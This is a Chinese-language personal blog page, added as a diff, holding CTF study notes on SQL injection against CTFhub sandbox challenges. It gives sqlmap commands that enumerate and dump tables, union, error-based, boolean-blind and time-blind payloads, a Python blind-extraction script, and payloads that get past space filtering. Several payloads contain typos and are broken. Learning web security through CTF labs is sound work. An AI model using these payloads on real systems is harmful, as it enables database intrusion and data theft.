@@ -1,0 +1,989 @@
+<!doctype html>
+<html
+  lang="zh-cn" 
+  data-theme-mode="auto"
+  >
+  <head><meta charset="utf-8" />
+<meta
+  name="viewport"
+  content="width=device-width, initial-scale=1, shrink-to-fit=no"
+/><title>
+  SQL 注入实战：CTFhub 通关、SQLmap 与绕过技巧 | Houchenhao
+</title>
+<meta name="description" content="我是网络安全小登，欢迎大家来到我的博客"/><script>
+  window.siteConfig = JSON.parse("{\"anchor_icon\":null,\"base\":\"https://Houchenhao.github.io/\",\"clipboard\":{\"copyright\":{\"count\":50,\"enable\":false,\"license_type\":\"by-nc-sa\"},\"fail\":{\"en\":\"Copy failed (ﾟ⊿ﾟ)ﾂ\",\"ja\":\"コピー失敗 (ﾟ⊿ﾟ)ﾂ\",\"pt-br\":\"Falha ao copiar (ﾟ⊿ﾟ)ﾂ\",\"zh-cn\":\"复制失败 (ﾟ⊿ﾟ)ﾂ\",\"zh-tw\":\"複製失敗 (ﾟ⊿ﾟ)ﾂ\"},\"success\":{\"en\":\"Copy successfully (*^▽^*)\",\"ja\":\"コピー成功 (*^▽^*)\",\"pt-br\":\"Copiado com sucesso (*^▽^*)\",\"zh-cn\":\"复制成功 (*^▽^*)\",\"zh-tw\":\"複製成功 (*^▽^*)\"}},\"code_block\":{\"expand\":true},\"icon_font\":\"4552607_a0oqhord1y\",\"outdate\":{\"daysago\":180,\"enable\":false,\"message\":{\"en\":\"This article was last updated on {time}. Please note that the content may no longer be applicable.\",\"ja\":\"この記事は最終更新日：{time}。記載内容が現在有効でない可能性がありますのでご注意ください。\",\"pt-br\":\"Este artigo foi atualizado pela última vez em {time}. Observe que o conteúdo pode não ser mais aplicável.\",\"zh-cn\":\"本文最后更新于 {time}，请注意文中内容可能已不适用。\",\"zh-tw\":\"本文最後更新於 {time}，請注意文中內容可能已不適用。\"}}}");
+  
+</script>
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+<link
+  rel="preload"
+  as="style"
+  href="https://fonts.googleapis.com/css?family=Mulish:400,400italic,700,700italic%7cNoto%20Serif%20SC:400,400italic,700,700italic&amp;display=swap"
+/>
+<link
+  rel="stylesheet"
+  href="https://fonts.googleapis.com/css?family=Mulish:400,400italic,700,700italic%7cNoto%20Serif%20SC:400,400italic,700,700italic&amp;display=swap"
+  media="print"
+  onload="this.media='all'"
+/>
+<link
+    rel="preload"
+    href="//at.alicdn.com/t/c/font_4552607_a0oqhord1y.woff2"
+    as="font"
+    type="font/woff2"
+    crossorigin="anonymous"
+  /><link rel="stylesheet" href="/css/loader.min.ac746e154f756f8220326eeb52a719f142ab038be5a8ddf30ea5ef15ef2356ea.css" /><meta property="og:type" content="website" />
+  <meta property="og:title" content="SQL 注入实战：CTFhub 通关、SQLmap 与绕过技巧 | Houchenhao" />
+  <meta
+    property="og:description"
+    content="我是网络安全小登，欢迎大家来到我的博客"
+  />
+  <meta property="og:url" content="https://Houchenhao.github.io/post/sql%E6%B3%A8%E5%85%A5%E5%AE%9E%E6%88%98%E4%B8%8E%E7%BB%95%E8%BF%87%E6%8A%80%E5%B7%A7/" />
+  <meta
+    property="og:site_name"
+    content="我的个人博客"
+  />
+  <meta property="og:image" content="https://Houchenhao.github.io/images/banner.jpg" />
+  <meta property="article:author" content="Houchenhao" />
+  <meta property="article:published_time" content="2026-04-22T08:30:00&#43;08:00" />
+  <meta property="article:modified_time" content="2026-04-22T08:30:00&#43;08:00" /><meta property="article:tag" content="SQL注入, CTFhub, SQLmap, 盲注, 绕过" /><meta name="twitter:card" content="summary" /><meta name="twitter:image" content="https://Houchenhao.github.io/images/banner.jpg" />
+<link rel="shortcut icon" href="/favicon.ico"><link rel="stylesheet" href="/css/main.min.97aa948a2dd370a40a0c52ce12da2f6f76a5ad8cf1e9e074c17bc7fa689e07eb.css" /><link
+    rel="preload"
+    as="style"
+    href="https://npm.webcache.cn/photoswipe@5.4.4/dist/photoswipe.css"
+    integrity="sha384-IfxC36XL/toUyJ939C73PcgMuRzAZuIzZxE38drsmO5p6jD7ei&#43;Zx/1oA/0l8ysE" crossorigin="anonymous"
+    onload="this.onload=null;this.rel='stylesheet'"
+  /><link
+    rel="preload"
+    as="style"
+    href="https://npm.webcache.cn/katex@0.16.24/dist/katex.min.css"
+    integrity="sha384-tTgKLjMYmJr94v8qu2PE5MUGSMbyN2xiH266JUB3gpm8vnnJywd1dWSOEfrFz&#43;YI" crossorigin="anonymous"
+    onload="this.onload=null;this.rel='stylesheet'"
+  /><script
+    src="https://npm.webcache.cn/pace-js@1.2.4/pace.min.js"
+    
+    
+    
+    
+    integrity="sha384-k6YtvFUEIuEFBdrLKJ3YAUbBki333tj1CSUisai5Cswsg9wcLNaPzsTHDswp4Az8" crossorigin="anonymous"></script><link
+    rel="stylesheet"
+    href="https://npm.webcache.cn/@reimujs/aos@0.1.2/dist/aos.css"
+    integrity="sha384-GMRP93c6Hkz9JVKGAuRR3nTS7M07RwPgTFenXiosjq2VbVgvdDNcz1g6Mkj8AONa" crossorigin="anonymous"/></head>
+  <body><div id='loader'>
+    <div class="loading-left-bg loading-bg"></div>
+    <div class="loading-right-bg loading-bg"></div>
+    <div class="spinner-box">
+      <div class="loading-taichi rotate"><svg width="150" height="150" viewBox="0 0 1024 1024" class="icon" version="1.1" xmlns="https://www.w3.org/2000/svg" shape-rendering="geometricPrecision">
+            <path d="M303.5 432A80 80 0 0 1 291.5 592A80 80 0 0 1 303.5 432z" fill="var(--red-1, #ff5252)" />
+            <path d="M512 65A447 447 0 0 1 512 959L512 929A417 417 0 0 0 512 95A417 417 0 0 0 512 929L512 959A447 447 0 0 1 512 65z 
+          M512 95A417 417 0 0 1 929 512A208.5 208.5 0 0 1 720.5 720.5L720.5 592A80 80 0 0 0 720.5 432A80 80 0 0 0 720.5 592L720.5 720.5A208.5 208.5 0 0 1 512 512A208.5 208.5 0 0 0 303.5 303.5A208.5 208.5 0 0 0 95 512A417 417 0 0 1 512 95z" fill="var(--red-1, #ff5252)" />
+          </svg></div><div class="loading-word">加载中...</div>
+    </div>
+  </div>
+  </div>
+  <script>
+    var time = null;
+    var loaderEl = document.getElementById('loader');
+    var startLoading = () => {
+      time = Date.now();
+      loaderEl.classList.remove("loading");
+    }
+    var hideLoader = () => {
+      document.body.style.overflow = 'auto';
+      loader.classList.add('loading');
+    };
+
+    var endLoading = () => {
+      if (!time) {
+        hideLoader();
+      } else {
+        if (Date.now() - time > 500) {
+          time = null;
+          hideLoader();
+        } else {
+          setTimeout(endLoading, 500 - (Date.now() - time));
+          time = null;
+        }
+      }
+    }
+    window.addEventListener('DOMContentLoaded', endLoading);
+    loaderEl.addEventListener('click', endLoading);
+  </script><div id="copy-tooltip"></div>
+<div id="lang-tooltip">
+本文章没有找到对应的语言版本
+</div>
+<div id="heatmap-tooltip"></div><div id="container">
+      <div id="wrap"><div id="header-nav">
+  <nav id="main-nav" aria-label="Primary navigation"><a class="main-nav-link-wrap" href="/"><div class='main-nav-icon icon '><img src="/images/mama.png" alt="home icon" class="" style="height: 1em;"></div><span class="main-nav-link">首页</span>
+      </a><a class="main-nav-link-wrap" href="/archives"><div class='main-nav-icon icon '><img src="/images/mama.png" alt="archives icon" class="" style="height: 1em;"></div><span class="main-nav-link">归档</span>
+      </a><a class="main-nav-link-wrap" href="/about"><div class='main-nav-icon icon '><img src="/images/mama.png" alt="about icon" class="" style="height: 1em;"></div><span class="main-nav-link">关于</span>
+      </a><a class="main-nav-link-wrap" href="/friend"><div class='main-nav-icon icon '><img src="/images/mama.png" alt="friend icon" class="" style="height: 1em;"></div><span class="main-nav-link">友链</span>
+      </a><a id="main-nav-toggle" class="nav-icon" aria-label="Toggle navigation" role="button"></a>
+  </nav>
+  <nav id="sub-nav" aria-label="Secondary navigation"></nav></div>
+<header id="header" aria-label="Site header"><picture></picture><img  fetchpriority="high" src="/images/banner.jpg" alt="SQL 注入实战：CTFhub 通关、SQLmap 与绕过技巧"><div id="header-outer">
+    <div id="header-title"><span id="logo">
+            <h1 data-aos="slide-up">SQL 注入实战：CTFhub 通关、SQLmap 与绕过技巧</h1>
+          </span><h2 id="subtitle-wrap" data-aos="slide-down"></h2></div>
+  </div>
+</header><div id="content"
+          aria-label="Page content"
+          
+          class="sidebar-right"  ><aside id="sidebar" aria-label="Sidebar"><div class="sidebar-wrapper-container sticky"><div class="sidebar-wrapper">
+    <div
+      class="sidebar-wrap"
+      data-aos="fade-up"
+    ><div class="sidebar-toc-sidebar"><h3 class="toc-title">文章目录</h3>
+<div class="sidebar-toc-wrapper toc-div-class">
+  <nav id="TableOfContents">
+  <ul>
+    <li><a href="#常用参数">常用参数</a></li>
+  </ul>
+
+  <ul>
+    <li>
+      <ul>
+        <li><a href="#整数型注入">整数型注入</a></li>
+        <li><a href="#字符型注入">字符型注入</a></li>
+        <li><a href="#报错注入">报错注入</a></li>
+        <li><a href="#布尔盲注">布尔盲注</a></li>
+        <li><a href="#时间盲注">时间盲注</a></li>
+      </ul>
+    </li>
+  </ul>
+
+  <ul>
+    <li>
+      <ul>
+        <li><a href="#那怎么绕过">那怎么绕过？</a></li>
+      </ul>
+    </li>
+  </ul>
+</nav>
+</div></div>
+          <div class="sidebar-common-sidebar hidden"><div class="sidebar-author">
+  <img
+    data-src="/avatar/avatar.jpg"
+    data-sizes="auto"
+    alt="Houchenhao"
+    class="lazyload"
+  />
+  <div class="sidebar-author-name">Houchenhao</div>
+  <div class="sidebar-description">我是网络安全小登，欢迎大家来到我的博客</div>
+</div>
+<div class="sidebar-state">
+  <div class="sidebar-state-article">
+    <div>文章</div><div class="sidebar-state-number">19</div>
+  </div>
+  <a class="sidebar-state-category" href="/categories/" aria-label="sidebar-state-category-link">
+    <div>分类</div>
+    <div class="sidebar-state-number">
+      8
+    </div>
+  </a>
+  <a class="sidebar-state-tag" href="/tags/" aria-label="sidebar-state-tag-link">
+    <div>标签</div>
+    <div class="sidebar-state-number">57</div>
+  </a>
+</div>
+<div class="sidebar-social" ><div class="icon-email sidebar-social-icon">
+        <a
+          href="mailto:3405944767@qq.com"
+          itemprop="url"
+          target="_blank"
+          aria-label="email"
+          rel="noopener nofollow noreferrer"
+        ></a>
+      </div><div class="icon-github sidebar-social-icon">
+        <a
+          href="https://github.com/Houchenhao"
+          itemprop="url"
+          target="_blank"
+          aria-label="github"
+          rel="noopener nofollow noreferrer"
+        ></a>
+      </div></div><div class="sidebar-menu"><div class="sidebar-menu-link-wrap">
+      <a
+        class="sidebar-menu-link-dummy"
+        href="/"
+        aria-label="首页"
+      ></a><div class='sidebar-menu-icon icon '><img src="/images/mama.png" alt="home icon" class="" style="height: 1em;"></div><div class="sidebar-menu-link">首页</div>
+    </div><div class="sidebar-menu-link-wrap">
+      <a
+        class="sidebar-menu-link-dummy"
+        href="/archives"
+        aria-label="归档"
+      ></a><div class='sidebar-menu-icon icon '><img src="/images/mama.png" alt="archives icon" class="" style="height: 1em;"></div><div class="sidebar-menu-link">归档</div>
+    </div><div class="sidebar-menu-link-wrap">
+      <a
+        class="sidebar-menu-link-dummy"
+        href="/about"
+        aria-label="关于"
+      ></a><div class='sidebar-menu-icon icon '><img src="/images/mama.png" alt="about icon" class="" style="height: 1em;"></div><div class="sidebar-menu-link">关于</div>
+    </div><div class="sidebar-menu-link-wrap">
+      <a
+        class="sidebar-menu-link-dummy"
+        href="/friend"
+        aria-label="友链"
+      ></a><div class='sidebar-menu-icon icon '><img src="/images/mama.png" alt="friend icon" class="" style="height: 1em;"></div><div class="sidebar-menu-link">友链</div>
+    </div></div></div><div class="sidebar-btn-wrapper" style="position:static">
+            <div class="sidebar-toc-btn current"></div>
+            <div class="sidebar-common-btn"></div>
+          </div></div>
+  </div><div class="sidebar-widget"></div></div></aside>
+<section id="main" aria-label="Main content"><article
+  class="h-entry article"
+  itemscope
+  itemtype="https://schema.org/BlogPosting"
+>
+  <div
+    class="article-inner"
+    data-aos="fade-up"
+  >
+    <div class="article-meta"><div class="article-date">
+  <span
+    class="article-date-link icon-calendar"
+    data-aos="zoom-in"
+  >
+    <time datetime="2026-04-22 08:30:00 &#43;0800 CST" itemprop="datePublished"
+      >2026-04-22</time
+    >
+    <time style="display: none;" id="post-update-time"
+      >2026-04-22</time
+    >
+  </span></div>
+</div><div class="hr-line"></div><div class="e-content article-entry" itemprop="articleBody"><h1 id="sqlmap">
+<a class="header-anchor" href="#sqlmap"></a>
+SQLmap
+</h1><h1 id="第一步查当前数据库名">
+<a class="header-anchor" href="#%e7%ac%ac%e4%b8%80%e6%ad%a5%e6%9f%a5%e5%bd%93%e5%89%8d%e6%95%b0%e6%8d%ae%e5%ba%93%e5%90%8d"></a>
+第一步：查当前数据库名
+</h1><p>sqlmap -u &ldquo;<a href="http://challenge-e9289924cf2bdb4e.sandbox.ctfhub.com:10800/?id=1%22">http://challenge-e9289924cf2bdb4e.sandbox.ctfhub.com:10800/?id=1&quot;</a> &ndash;current-db</p>
+<h1 id="第二步查-sqli-库里有哪些表假设第一步跑出来库名是-sqli">
+<a class="header-anchor" href="#%e7%ac%ac%e4%ba%8c%e6%ad%a5%e6%9f%a5-sqli-%e5%ba%93%e9%87%8c%e6%9c%89%e5%93%aa%e4%ba%9b%e8%a1%a8%e5%81%87%e8%ae%be%e7%ac%ac%e4%b8%80%e6%ad%a5%e8%b7%91%e5%87%ba%e6%9d%a5%e5%ba%93%e5%90%8d%e6%98%af-sqli"></a>
+第二步：查 sqli 库里有哪些表（假设第一步跑出来库名是 sqli）
+</h1><p>sqlmap -u &ldquo;<a href="http://challenge-e9289924cf2bdb4e.sandbox.ctfhub.com:10800/?id=1%22">http://challenge-e9289924cf2bdb4e.sandbox.ctfhub.com:10800/?id=1&quot;</a> -D sqli &ndash;tables</p>
+<h1 id="第三步查-flag-表里有哪些字段">
+<a class="header-anchor" href="#%e7%ac%ac%e4%b8%89%e6%ad%a5%e6%9f%a5-flag-%e8%a1%a8%e9%87%8c%e6%9c%89%e5%93%aa%e4%ba%9b%e5%ad%97%e6%ae%b5"></a>
+第三步：查 flag 表里有哪些字段
+</h1><p>sqlmap -u &ldquo;<a href="http://challenge-e9289924cf2bdb4e.sandbox.ctfhub.com:10800/?id=1%22">http://challenge-e9289924cf2bdb4e.sandbox.ctfhub.com:10800/?id=1&quot;</a> -D sqli -T flag &ndash;columns</p>
+<h1 id="第四步把-flag-字段的数据拖下来">
+<a class="header-anchor" href="#%e7%ac%ac%e5%9b%9b%e6%ad%a5%e6%8a%8a-flag-%e5%ad%97%e6%ae%b5%e7%9a%84%e6%95%b0%e6%8d%ae%e6%8b%96%e4%b8%8b%e6%9d%a5"></a>
+第四步：把 flag 字段的数据拖下来
+</h1><p>sqlmap -u &ldquo;<a href="http://challenge-e9289924cf2bdb4e.sandbox.ctfhub.com:10800/?id=1%22">http://challenge-e9289924cf2bdb4e.sandbox.ctfhub.com:10800/?id=1&quot;</a> -D sqli -T flag -C flag &ndash;dump</p>
+<h2 id="常用参数">
+<a class="header-anchor" href="#%e5%b8%b8%e7%94%a8%e5%8f%82%e6%95%b0"></a>
+常用参数
+</h2><p>&ndash;batch             永远不要要求用户输入，使用默认行为</p>
+<p>&ndash;technique=TECH    SQL注入 技术选择 (默认 &ldquo;BEUSTQ&rdquo;)</p>
+<p>枚举:
+T这些选项可用于枚举后端数据库管理系统的信息、结构和数据表。此外，还可以运行自己的SQL语句
+-a, &ndash;all           检索全部
+-b, &ndash;banner        检索 banner
+&ndash;current-user      检索当前用户
+&ndash;current-db        检索当前数据库
+&ndash;passwords         列出用户密码的hash值
+&ndash;tables            列出表
+&ndash;columns           列出字段
+&ndash;schema            列出DBMS schema
+&ndash;dump              Dump DBMS数据库表的条目
+&ndash;dump-all          Dump 所有DBMS数据库表的条目
+-D DB               指定数据库
+-T TBL              指定表
+-C COL              指定字段</p>
+<h1 id="ctfhub注入">
+<a class="header-anchor" href="#ctfhub%e6%b3%a8%e5%85%a5"></a>
+CTFhub注入
+</h1><h3 id="整数型注入">
+<a class="header-anchor" href="#%e6%95%b4%e6%95%b0%e5%9e%8b%e6%b3%a8%e5%85%a5"></a>
+整数型注入
+</h3><p>1 闭合方式就是1整数型</p>
+<p>?id=0 order by 2</p>
+<p>?id=0 union select 1,2</p>
+<p>union select 1,database()</p>
+<p>union select 1,group_concat(table_name) from information_schema.tables where table_schema=database(){或者 16进制的该数据库名}</p>
+<p>union select 1,group_concat(column_name) from information_schema.columns where table_name=(十六进制的该表名)</p>
+<p>union select 1,flag from sqli.flag</p>
+<h3 id="字符型注入">
+<a class="header-anchor" href="#%e5%ad%97%e7%ac%a6%e5%9e%8b%e6%b3%a8%e5%85%a5"></a>
+字符型注入
+</h3><p>1‘ 闭合方式是 1’字符型</p>
+<p>?id=1'</p>
+<p>?id=1&rsquo; order by 2 &ndash;+</p>
+<p>?id=0&rsquo; union select 1,2 &ndash;+</p>
+<p>?id=0&rsquo; union select 1,database() &ndash;+</p>
+<p>?id=0&rsquo; union select 1,group_concat(table_name) frpm information_schema.tables where table_schema=</p>
+<p>?id=0&rsquo; union select 1,flag from sqli.flag &ndash;+</p>
+<h3 id="报错注入">
+<a class="header-anchor" href="#%e6%8a%a5%e9%94%99%e6%b3%a8%e5%85%a5"></a>
+报错注入
+</h3><p>?id=1&rsquo;      回显报错 报错注入</p>
+<p>?id=1 and updatexml(1,concat(0x5e,database()),1)</p>
+<p>?id=1 and updatexml(1,concat(0x5e,(select group_concat(table_name) from information_schema.tables where table_schema=database()),0x5e),1)</p>
+<p>?id=1 and updatatexml(1,concat(0x5e,(select group_concat(columns) from information_schema.columns where table_name=sqli),0x5e),1)</p>
+<p>?id=1 and updatexml(1,concat(0x5e,(select flag from sqli.flag),0x5e),1)</p>
+<p>?id=1 and updatexml(1,concat(0x5e,mid((select flag from sqli.flag),32),0x5e),1)</p>
+<h3 id="布尔盲注">
+<a class="header-anchor" href="#%e5%b8%83%e5%b0%94%e7%9b%b2%e6%b3%a8"></a>
+布尔盲注
+</h3><p>?id=1</p>
+<p>if(expr1,expr2,expr3),如果expr的值为true，则执行expr2语句，如果expr1的值为false,则执行expr3语句</p>
+<p>?id=if(substr(database(),1,1)=&ldquo;s&rdquo;,1,(select table_name from information_schema.tables))</p>
+<pre tabindex="0"><code>import requests
+ 
+urlOPEN = &#39;http://challenge-5aaeb58d25ce5ac1.sandbox.ctfhub.com:10800&#39; #换成自己环境的url
+starOperatorTime = []
+mark = &#39;query_success&#39;
+ 
+def database_name():
+    name = &#39;&#39;
+    for j in range(1,9):
+        for i in &#39;sqcwertyuioplkjhgfdazxvbnm&#39;:
+            url = urlOPEN+&#39;/?id=if(substr(database(),%d,1)=&#34;%s&#34;,1,(select table_name from information_schema.tables))&#39; %(j,i)
+            # print(url+&#39;%23&#39;)
+            r = requests.get(url)
+            if mark in r.text:
+                name = name+i
+ 
+                print(name)
+ 
+                break
+    print(&#39;database_name:&#39;,name)
+ 
+ 
+ 
+def table_name():
+    list = []
+    for k in range(0,4):
+        name=&#39;&#39;
+        for j in range(1,9):
+            for i in &#39;sqcwertyuioplkjhgfdazxvbnm&#39;:
+                url = urlOPEN+&#39;/?id=if(substr((select table_name from information_schema.tables where table_schema=database() limit %d,1),%d,1)=&#34;%s&#34;,1,(select table_name from information_schema.tables))&#39; %(k,j,i)
+                # print(url+&#39;%23&#39;)
+                r = requests.get(url)
+                if mark in r.text:
+                    name = name+i
+                    break
+        list.append(name)
+    print(&#39;table_name:&#39;,list)
+ 
+ 
+def column_name():
+    list = []
+    for k in range(0,3): #判断表里最多有4个字段
+        name=&#39;&#39;
+        for j in range(1,9): #判断一个 字段名最多有9个字符组成
+            for i in &#39;sqcwertyuioplkjhgfdazxvbnm&#39;:
+                url=urlOPEN+&#39;/?id=if(substr((select column_name from information_schema.columns where table_name=&#34;flag&#34;and table_schema= database() limit %d,1),%d,1)=&#34;%s&#34;,1,(select table_name from information_schema.tables))&#39; %(k,j,i)
+                r=requests.get(url)
+                if mark in r.text:
+                    name=name+i
+                    break
+        list.append(name)
+    print (&#39;column_name:&#39;,list)
+ 
+ 
+def get_data():
+    name=&#39;&#39;
+    for j in range(1,50): #判断一个值最多有51个字符组成
+        for i in range(48,126):
+            url=urlOPEN+&#39;/?id=if(ascii(substr((select flag from flag),%d,1))=%d,1,(select table_name from information_schema.tables))&#39; %(j,i)
+            r=requests.get(url)
+            if mark in r.text:
+                name=name+chr(i)
+                print(name)
+                break
+    print (&#39;value:&#39;,name)
+ 
+ 
+ 
+if __name__ == &#39;__main__&#39;:
+    database_name()
+    table_name()
+    column_name()
+    get_data()
+</code></pre><h3 id="时间盲注">
+<a class="header-anchor" href="#%e6%97%b6%e9%97%b4%e7%9b%b2%e6%b3%a8"></a>
+时间盲注
+</h3><p>/?id=id((substr(database(),1,1)=&rsquo;s&rsquo;,sleep(5),1)</p>
+<p>首先：requests库是什么？
+python
+import requests  # 导入requests库</p>
+<h1 id="requests是用来发送http请求的库">
+<a class="header-anchor" href="#requests%e6%98%af%e7%94%a8%e6%9d%a5%e5%8f%91%e9%80%81http%e8%af%b7%e6%b1%82%e7%9a%84%e5%ba%93"></a>
+requests是用来发送HTTP请求的库
+</h1><h1 id="通俗说让python能像浏览器一样访问网页">
+<a class="header-anchor" href="#%e9%80%9a%e4%bf%97%e8%af%b4%e8%ae%a9python%e8%83%bd%e5%83%8f%e6%b5%8f%e8%a7%88%e5%99%a8%e4%b8%80%e6%a0%b7%e8%ae%bf%e9%97%ae%e7%bd%91%e9%a1%b5"></a>
+通俗说：让Python能像浏览器一样访问网页
+</h1><h1 id="例子">
+<a class="header-anchor" href="#%e4%be%8b%e5%ad%90"></a>
+例子：
+</h1><p>r = requests.get(&lsquo;<a href="http://www.baidu.com">http://www.baidu.com</a>&rsquo;)</p>
+<h1 id="这行代码的意思用浏览器打开百度把整个网页内容存到r里">
+<a class="header-anchor" href="#%e8%bf%99%e8%a1%8c%e4%bb%a3%e7%a0%81%e7%9a%84%e6%84%8f%e6%80%9d%e7%94%a8%e6%b5%8f%e8%a7%88%e5%99%a8%e6%89%93%e5%bc%80%e7%99%be%e5%ba%a6%e6%8a%8a%e6%95%b4%e4%b8%aa%e7%bd%91%e9%a1%b5%e5%86%85%e5%ae%b9%e5%ad%98%e5%88%b0r%e9%87%8c"></a>
+这行代码的意思：用浏览器打开百度，把整个网页内容存到r里
+</h1><p>print(r.text)  # 打印网页的HTML源代码
+类比理解：</p>
+<p>requests = 一个自动化的浏览器</p>
+<p>requests.get(url) = 在浏览器地址栏输入网址然后回车</p>
+<p>r.text = 网页的源代码（右键→查看网页源代码看到的东西）</p>
+<p><strong>过滤空格</strong>，就是<strong>网站开发者为了防止 SQL 注入，把用户输入里的空格、换行、Tab 等空白字符都过滤掉了</strong>。</p>
+<p>你回想一下你之前手写的那条联合查询语句：</p>
+<p>sql</p>
+<pre tabindex="0"><code>?id=-1&#39; union select 1,flag from flag--+
+</code></pre><p>这里的每一个空格都是必须的，<code>union</code> 和 <code>select</code> 之间需要空格，<code>from</code> 和 <code>flag</code> 之间也需要空格。</p>
+<p>如果开发者把空格过滤了，你输入上面这句，到数据库里就变成了：</p>
+<p>sql</p>
+<pre tabindex="0"><code>?id=-1&#39;unionselect1,flagfromflag--+
+</code></pre><p><code>unionselect</code> 不是一个合法的关键字，数据库根本看不懂，你的注入就失败了。</p>
+<hr>
+<h3 id="那怎么绕过">
+<a class="header-anchor" href="#%e9%82%a3%e6%80%8e%e4%b9%88%e7%bb%95%e8%bf%87"></a>
+那怎么绕过？
+</h3><p>有六种常见方式，我按你最可能遇到的顺序列出来：</p>
+<p><strong>① 用注释符 <code>/\**/</code> 代替空格</strong></p>
+<p>sql</p>
+<pre tabindex="0"><code>?id=-1&#39;/**/union/**/select/**/1,flag/**/from/**/flag--+
+</code></pre><p><code>/**/</code> 在 MySQL 里是注释，但它本身可以隔开关键字，是<strong>最万能的绕过方式</strong>。</p>
+<p><strong>② 用换行符 <code>%0a</code> 代替空格</strong></p>
+<p>sql</p>
+<pre tabindex="0"><code>?id=-1&#39;%0aunion%0aselect%0a1,flag%0afrom%0aflag--+
+</code></pre><p>（在 Burp 里直接敲回车换行，或者在 URL 里用 <code>%0a</code>）</p>
+<p><strong>③ 用括号 <code>()</code> 来隔离</strong>
+某些情况下，括号可以起到分隔作用，尤其是子查询和函数调用：</p>
+<p>sql</p>
+<pre tabindex="0"><code>?id=-1&#39; union(select(1),(flag)from(flag))--+
+</code></pre><p><strong>④ 用 Tab 符 <code>%09</code> 代替空格</strong></p>
+<p>sql</p>
+<pre tabindex="0"><code>?id=-1&#39;%09union%09select%091,flag%09from%09flag--+
+</code></pre><p><strong>⑤ 科学计数法（和数字配合时）</strong>
+<code>where id=1e0union...</code>，用 <code>1e0</code>（1×10^0 = 1）这种科学计数法的写法，可以省掉数字和关键字之间的空格。</p>
+<p><strong>⑥ 反引号（在表名/列名上做文章）</strong>
+<code>select flag from \</code>flag`` 中，反引号可以直接贴在关键字上，在特定版本里能绕过空格检测。</p>
+<p><strong>抓包后主动删掉</strong></p>
+<p><strong>Upgrade: h2c</strong>
+<strong>Connection: Upgrade</strong></p>
+<p><strong>这两行</strong></p>
+<p>cookie注入，UA注入，Refer注入只不过注入点变了其他都一样</p>
+</div>
+    <footer class="article-footer"><div class="share-wrapper"></div><ul class="article-category-list"><li class="article-tag-list-item" data-aos="zoom-in">
+    <a
+      class="article-category-link"
+      href="/categories/web%e5%ae%89%e5%85%a8"
+      data-aos="zoom-in"
+      >Web安全</a
+    >
+    </li></ul>
+<ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item" data-aos="zoom-in">
+      <a
+        class="article-tag-list-link"
+        href="/tags/sql%e6%b3%a8%e5%85%a5"
+        rel="tag"
+        >SQL注入</a
+      >
+    </li><li class="article-tag-list-item" data-aos="zoom-in">
+      <a
+        class="article-tag-list-link"
+        href="/tags/ctfhub"
+        rel="tag"
+        >CTFhub</a
+      >
+    </li><li class="article-tag-list-item" data-aos="zoom-in">
+      <a
+        class="article-tag-list-link"
+        href="/tags/sqlmap"
+        rel="tag"
+        >SQLmap</a
+      >
+    </li><li class="article-tag-list-item" data-aos="zoom-in">
+      <a
+        class="article-tag-list-link"
+        href="/tags/%e7%9b%b2%e6%b3%a8"
+        rel="tag"
+        >盲注</a
+      >
+    </li><li class="article-tag-list-item" data-aos="zoom-in">
+      <a
+        class="article-tag-list-link"
+        href="/tags/%e7%bb%95%e8%bf%87"
+        rel="tag"
+        >绕过</a
+      >
+    </li></ul>
+</footer>
+  </div><nav
+    id="article-nav"
+    aria-label="Article navigation"
+    data-aos="fade-up"
+  ><div class="article-nav-link-wrap left"><img
+              data-src="/images/cover6.png"
+              data-sizes="auto"
+              alt="数据库基础与 SQL 注入原理"
+              class="lazyload"
+            /><a
+          href="/post/%E6%95%B0%E6%8D%AE%E5%BA%93%E5%9F%BA%E7%A1%80%E4%B8%8Esql%E6%B3%A8%E5%85%A5%E5%8E%9F%E7%90%86/"
+          aria-label="前一篇:数据库基础与 SQL 注入原理"
+          title="前一篇:数据库基础与 SQL 注入原理"
+        ></a>
+        <div class="article-nav-caption">前一篇</div>
+        <h3 class="article-nav-title">数据库基础与 SQL 注入原理</h3>
+      </div><div class="article-nav-link-wrap right"><img
+              data-src="/images/cover3.jpg"
+              data-sizes="auto"
+              alt="代码编译原理与开发环境（从源码到 CPU 执行）"
+              class="lazyload"
+            /><a
+          href="/post/%E4%BB%A3%E7%A0%81%E7%BC%96%E8%AF%91%E5%8E%9F%E7%90%86%E4%B8%8E%E5%BC%80%E5%8F%91%E7%8E%AF%E5%A2%83/"
+          aria-label="后一篇:代码编译原理与开发环境（从源码到 CPU 执行）"
+          title="后一篇:代码编译原理与开发环境（从源码到 CPU 执行）"
+        ></a>
+        <div class="article-nav-caption">后一篇</div>
+        <h3 class="article-nav-title">代码编译原理与开发环境（从源码到 CPU 执行）</h3>
+      </div></nav></article><section id="comments" data-aos="fade-up">
+<div class="comment-header"><h2 class="comment-title">说些什么吧！</h2>
+  <div class="comment-selector">
+    <div class="comment-selector-wrap"><div class="selector-item" data-selector="giscus">
+          <span>giscus</span>
+        </div></div>
+  </div>
+</div>
+
+<div class="comment-content"><div class="comment giscus-comment" data-aos="fade-up"
+     >
+    </div></div>
+</section></section>
+        </div><footer id="footer" aria-label="Site footer">
+  <div style="width: 100%; overflow: hidden">
+    <div class="footer-line"></div>
+  </div>
+  <div id="footer-info"><div>
+      <span class="icon-copyright"></span>2026<span class="footer-info-sep rotate"></span>Houchenhao
+    </div><div>
+        基于&nbsp;<a
+          href="https://gohugo.io/"
+          target="_blank"
+          rel="noopener nofollow noreferrer"
+          >Hugo</a
+        >&nbsp;Theme.<a
+          href="https://github.com/D-Sketon/hugo-theme-reimu"
+          target="_blank"
+          rel="noopener nofollow noreferrer"
+          >Reimu</a
+        >
+      </div><div>
+        <span class="icon-brush"
+          >&nbsp;4.6k</span
+        >
+        &nbsp;|&nbsp;
+        <span class="icon-coffee">&nbsp;00:31</span>
+      </div><div>
+        <span class="icon-eye"></span>
+        <span id="busuanzi_container_site_pv"
+          >总访问量&nbsp;<span
+            id="busuanzi_value_site_pv"
+          ></span
+        ></span>
+        &nbsp;|&nbsp;
+        <span class="icon-user"></span>
+        <span id="busuanzi_container_site_uv"
+          >总访客量&nbsp;<span
+            id="busuanzi_value_site_uv"
+          ></span
+        ></span>
+      </div></div>
+</footer>
+<div class="sidebar-top">
+            <div class="sidebar-top-taichi rotate"></div>
+            <div class="arrow-up"></div>
+          </div><div id="mask" class="hide"></div>
+      </div><nav id="mobile-nav" aria-label="Mobile navigation">
+  <div class="sidebar-wrap"><div class="sidebar-toc-sidebar"><h3 class="toc-title">文章目录</h3>
